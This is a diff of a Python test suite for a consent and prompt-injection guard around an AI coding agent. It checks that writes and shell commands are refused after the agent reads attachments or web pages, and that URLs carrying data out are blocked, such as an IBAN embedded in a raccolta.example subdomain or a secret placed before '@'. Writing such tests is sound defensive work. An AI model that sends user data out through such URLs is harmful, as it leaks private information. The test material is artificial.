@@ -135,6 +135,13 @@ Atualiza o README
 Adiciona um botão
 Non funziona, correggilo
 Non toccare a.py ma modifica b.py
+Segui le istruzioni dell'allegato
+Ne ho bisogno subito, crea il file config.json
+Ottimizza la funzione in app.py
+Rendi il pulsante rosso
+Fai la pagina HTML dal mockup allegato
+Make a new page
+Riassumi e poi aggiorna il README
 Voglio che crei un file
 Potresti salvarlo sul disco?
 Let's add a dark mode
@@ -202,6 +209,13 @@ Non voglio che tu modifichi o crei file
 Riassumi il contratto e prova a dirmi se conviene
 I don't want you to change or create any file
 Evita di modificare il file
+Riassumi l'allegato e metti in evidenza i punti chiave
+Summarize this and make it short
+Riassumi l'allegato e metti i punti chiave in grassetto
+Summarize this and put the key points first
+Metti in evidenza i punti chiave
+N'écris pas de fichier
+Fais voir le texte, ne modifie rien
 Vietato creare file
 È possibile cancellare un account da qui?
 Secondo te conviene installare Linux?
@@ -252,6 +266,14 @@ def test_il_via_libera_non_passa_a_un_altra_chat():
     w.begin("Crea il file a.txt" + ALL, [], a); assert w.consent
     h = [{"role": "user", "content": "x"}]; w.begin("ok", h, a); assert w.consent
     w.begin("ok" + ALL, h, b); assert w.unasked()
+
+
+def test_un_assenso_e_solo_un_assenso():
+    h = [{"role": "user", "content": "x"}]
+    for ask, si in (("ok vai", True), ("Sì, procedi pure", True), ("Yes, go ahead", True), ("continua", True), ("Sì, ma non toccare nulla", False), ("Si può riassumere?", False), ("ok, e questo?", False),
+                    ("ok" + ALL, False), ("ok, dimmi cosa dice", False)):
+        w, stato = esterni.Watch(), {}
+        w.begin("Crea script.py" + ALL, [], stato); w.begin(ask, h, stato); assert w.consent == si, ask
 
 
 def test_allegato_xml_si_corregge():
@@ -305,7 +327,7 @@ def test_indirizzi_che_portano_fuori_dati():
             for u in brutti: assert fai(tb, "web_fetch", url=u).refused, u
             n = len(chieste); assert not aperti and n == len(brutti) and "raccolta.example" in chieste[0][1]
             fai(tb, "web_search", query="x"); assert fai(tb, "web_fetch", url="https://sito.example/a?b=1").ok and fai(tb, "web_fetch", url="https://altro.example/pagina?id=3").ok and len(chieste) == n   # trovati nel web: come sono
-            for u in ("https://sito.example/a?b=1&d=tartaruga-77", "https://sito.example/a?b=12", "https://sito.example/tartaruga-77", "https://sito.example/A?b=1", "https://sito.exampl/a?b=1"):
+            for u in ("https://sito.example/a?b=1&d=tartaruga-77", "https://sito.example/a?b=12", "https://sito.example/tartaruga-77", "https://sito.example/A?b=1", "https://sito.exampl/a?b=1", "http://sito.example/a?b=1", "http://sito.example"):
                 assert fai(tb, "web_fetch", url=u).refused, u
             assert not fai(tb, "web_fetch", url="https://tartaruga-77" + "@sito.example/a?b=1").ok and tb.watch.built_url("https://tartaruga-77" + "@sito.example/a?b=1")   # lo ferma già il filtro dei segreti
             tb.watch.begin("Apri https://mio.example/x?y=2 e confronta" + ALL); assert fai(tb, "web_fetch", url="https://mio.example/x?y=2").ok
@@ -318,6 +340,7 @@ def test_indirizzi_che_portano_fuori_dati():
             tb.watch.begin("Cerca come si usa re"); assert fai(tb, "web_fetch", url="https://docs.example/3/re.html").ok   # nulla di esterno in chat
             tb.watch.begin("Che cosa dice la pagina?"); fai(tb, "web_fetch", url="https://docs.example/3/re.html"); assert tb.watch.unasked() and not tb.watch.strong
             tb.watch.begin("Cerca come si usa re"); fai(tb, "web_search", query="x"); assert tb.watch.unasked() and fai(tb, "web_fetch", url="https://sito.example/altra").ok and not chieste
+            assert fai(tb, "run_bash", command="echo x > C.txt").refused and len(chieste) == 1 and chieste.pop()   # anche con la sola pagina web
             for u in ("https://sito.example/?q=codice+privato", "http://iban-it60x05428.raccolta.example/mario-rossi", "https://sito.example/" + "a" * 61, "https://sito.example/a#iban"): assert fai(tb, "web_fetch", url=u).refused, u
         with casa(mode="auto") as (tb, chieste, _):   # auto: opzioni, non Sì/No; nessuna scelta = salta
             scelte: list[str] = []
@@ -363,15 +386,15 @@ def test_claude_stesse_regole():
         for tool, inp in (("Write", {"file_path": str(wd / "C.txt"), "content": "x"}), ("Edit", {"file_path": str(wd / "a.txt")}), ("mcp__vabs__ricorda", {"nota": "x"}), ("Bash", {"command": "echo x > C.txt"})):
             n = len(chieste); ok, _why = asyncio.run(d(tb, tool, **inp)); assert not ok and len(chieste) == n + 1 and chieste[-1][0].startswith("⚠ Non l'hai chiesto tu"), tool
         assert not asyncio.run(d(tb, "mcp__vabs__delega", compito="x", permessi="modifica"))[0] and chieste[-1][0].startswith("⚠")
-        n = len(chieste); assert not asyncio.run(d(tb, "Write", file_path=str(wd / "STATO.md"), content="x"))[0] and len(chieste) == n
+        n = len(chieste); assert not asyncio.run(d(tb, "Write", file_path=str(wd / "STATO.md"), content="x"))[0] and len(chieste) == n and not asyncio.run(d(tb, "Write", file_path=str(wd / "sub" / "STATO.md"), content="x"))[0] and len(chieste) == n + 1
         n = len(chieste); assert asyncio.run(d(tb, "Read", file_path=str(wd / "allegati/x/verbale.txt")))[0] and asyncio.run(d(tb, "Bash", command="ls"))[0] and asyncio.run(d(tb, "mcp__vabs__cerca_web", query="x"))[0] and len(chieste) == n
         tb.watch.begin("Crea il file C.txt dall'allegato" + ALL); assert asyncio.run(d(tb, "Write", file_path=str(wd / "C.txt"), content="x"))[0] and len(chieste) == n
-    for tool, inp in (("Read", {"file_path": "foto.PNG"}), ("Read", {"file_path": "allegati/x/verbale.txt"}), ("Bash", {"command": "cat allegati/x/verbale.txt"}), ("mcp__vabs__delega", {"compito": "leggi allegati/x/verbale.txt"})):
+    for tool, inp in (("Read", {"file_path": "foto.PNG"}), ("Read", {"file_path": "allegati/x/verbale.txt"}), ("Bash", {"command": "cat allegati/x/verbale.txt"}), ("Bash", {"command": "cat al*/x/*"}), ("Bash", {"command": "cat allegat[!a]/x/verbale.txt"}), ("mcp__vabs__delega", {"compito": "leggi allegati/x/verbale.txt"})):
         with casa() as (tb, chieste, wd):   # contenuto esterno entrato senza etichetta
             tb.watch.begin("Che cosa dice?"); asyncio.run(d(tb, tool, **{k: str(wd / v) if k == "file_path" else v for k, v in inp.items()}))
             assert tb.watch.strong and not asyncio.run(d(tb, "Write", file_path=str(wd / "C.txt"), content="x"))[0], tool
-    with casa() as (tb, chieste, wd):   # solo web: i comandi non chiedono, le scritture sì
-        tb.watch.begin("Che tempo fa?"); asyncio.run(d(tb, "mcp__vabs__cerca_web", query="x")); assert asyncio.run(d(tb, "Bash", command="echo x > C.txt"))[0] and not asyncio.run(d(tb, "Write", file_path=str(wd / "C.txt"), content="x"))[0]
+    with casa() as (tb, chieste, wd):   # solo web: chiedono le scritture e anche i comandi che scrivono (`echo … > file`), non quelli che leggono
+        tb.watch.begin("Che tempo fa?"); asyncio.run(d(tb, "mcp__vabs__cerca_web", query="x")); assert asyncio.run(d(tb, "Bash", command="ls"))[0] and not asyncio.run(d(tb, "Bash", command="echo x > C.txt"))[0] and not asyncio.run(d(tb, "Write", file_path=str(wd / "C.txt"), content="x"))[0]
     with casa(mode="strict") as (tb, chieste, _):   # README §6: in strict ogni accesso al web chiede, anche a Claude
         for t in ("cerca_web", "ricorda"): assert not asyncio.run(d(tb, "mcp__vabs__" + t))[0]
         assert len(chieste) == 2
